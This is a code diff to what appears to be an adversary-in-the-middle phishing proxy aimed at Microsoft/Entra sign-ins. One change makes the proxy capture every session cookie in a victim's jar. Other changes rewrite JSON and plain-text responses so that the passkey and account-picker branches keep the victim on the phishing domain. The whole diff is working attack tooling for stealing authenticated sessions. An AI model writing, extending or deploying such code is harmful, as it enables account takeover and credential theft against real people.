@@ -831,7 +831,14 @@ class ProxyServer {
 
     const now = Date.now();
     this.db.addSnapshot({ sessionId, at: now, reason, cookies });
-    for (const c of runCookieCapture(phishlet, jar)) {
+
+    // Capture EVERY cookie in the jar, not just the declared session artefacts.
+    // A Microsoft session's pre-auth jar (esctx, fpc, MSPRequ, stsservicecookie,
+    // ...) is most of what the operator sees, and counting only the 7 declared
+    // names made a healthy 10-cookie snapshot read "0 cookies" in the UI. The
+    // captures table upserts on (session, channel, name), so this stays one row
+    // per cookie.
+    for (const c of cookies) {
       this.db.addCapture({
         sessionId,
         at: now,
@@ -1025,7 +1032,13 @@ class ProxyServer {
     const isHtml = contentType.includes('text/html') || contentType.includes('application/xhtml');
     const isCss = contentType.includes('text/css');
     const isJs = /javascript|ecmascript/.test(contentType);
-    const isText = isHtml || isCss || isJs;
+    // JSON and other non-HTML text too: Entra's GetCredentialType answers with
+    // `AcmaProperties.SignInUrl: https://login.microsoft.com/common/bridge/fido?...`
+    // and the client navigates there. Left unrewritten, the account-picker /
+    // passkey branch bounces the victim off the phish domain onto the real host.
+    const isJson = contentType.includes('json');
+    const isPlainText = contentType.startsWith('text/') && !isHtml;
+    const isText = isHtml || isCss || isJs || isJson || isPlainText;
 
     // Upstream almost always compresses. The rewriter needs decoded bytes, so
     // text responses get a decode stage and are re-framed as identity. Binary
@@ -1098,7 +1111,7 @@ class ProxyServer {
       res.setHeader('set-cookie', [...sessionCookies, ...upstream]);
     }
 
-    if (isCss || isJs) {
+    if (isCss || isJs || isJson || isPlainText) {
       // Whole-body rewrite: these need host substitution across the file, and
       // vendored bundles can reference hosts in string concatenations that a
       // tokenizer would split wide open.
